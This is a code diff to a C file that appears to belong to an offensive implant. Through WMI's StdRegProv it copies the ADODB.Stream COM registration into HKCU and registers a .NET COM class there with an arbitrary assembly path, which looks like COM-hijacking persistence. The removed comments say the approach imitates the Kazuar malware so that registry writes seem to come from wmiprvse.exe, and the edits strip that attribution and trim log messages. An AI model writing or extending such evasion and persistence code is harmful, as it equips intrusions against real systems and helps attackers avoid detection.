@@ -1,6 +1,4 @@
 // wmi_registry.c — WMI-based Registry Operations
-// Kazuar uses WMI StdRegProv so registry writes appear from wmiprvse.exe
-// Technique: IWbemLocator -> ConnectServer -> ExecMethod on StdRegProv
 #include "global.h"
 
 #ifdef ENABLE_WMI_REGISTRY
@@ -102,7 +100,7 @@ static IWbemServices* ConnectWmi64(void) {
                           &IID_IWbemLocator, (LPVOID*)&pLoc);
     if (FAILED(hr)) return NULL;
 
-    // Force 64-bit registry view (like Kazuar)
+    // 64-bit registry view
     hr = CoCreateInstance(&CLSID_WbemContext, NULL, CLSCTX_INPROC_SERVER,
                           &IID_IWbemContext, (LPVOID*)&pCtx);
     if (SUCCEEDED(hr)) {
@@ -130,7 +128,7 @@ static IWbemServices* ConnectWmi64(void) {
 #define HKCU 0x80000001
 
 BOOL CopyADODBStreamRegistration(void) {
-    DebugLog("[WMI] Copying ADODB.Stream registration HKCR -> HKCU");
+    DebugLog("[WMI] Copying ADODB.Stream reg HKCR -> HKCU");
     IWbemServices* pSvc = ConnectWmi64();
     if (!pSvc) { DebugLog("[-] WMI connect failed"); return FALSE; }
 
@@ -144,7 +142,7 @@ BOOL CopyADODBStreamRegistration(void) {
     WmiSetStringValue(pSvc, HKCU, wszInproc, L"ThreadingModel", L"Both");
 
     pSvc->lpVtbl->Release(pSvc);
-    DebugLog("[WMI] ADODB.Stream registration copied to HKCU");
+    DebugLog("[WMI] Done");
     return TRUE;
 }
 
@@ -166,11 +164,11 @@ BOOL RegisterCOMClass(LPCWSTR wszClsid, LPCWSTR wszAssemblyPath) {
     WmiSetStringValue(pSvc, HKCU, wszInproc, L"RuntimeVersion", L"v4.0.30319");
 
     CHAR msg[512];
-    _snprintf_s(msg, sizeof(msg), _TRUNCATE, "[WMI] Registered COM class %ls", wszClsid);
+    _snprintf_s(msg, sizeof(msg), _TRUNCATE, "[WMI] Registered %ls", wszClsid);
     DebugLog(msg);
 
     pSvc->lpVtbl->Release(pSvc);
     return TRUE;
 }
 
-#endif // ENABLE_WMI_REGISTRY
+#endif
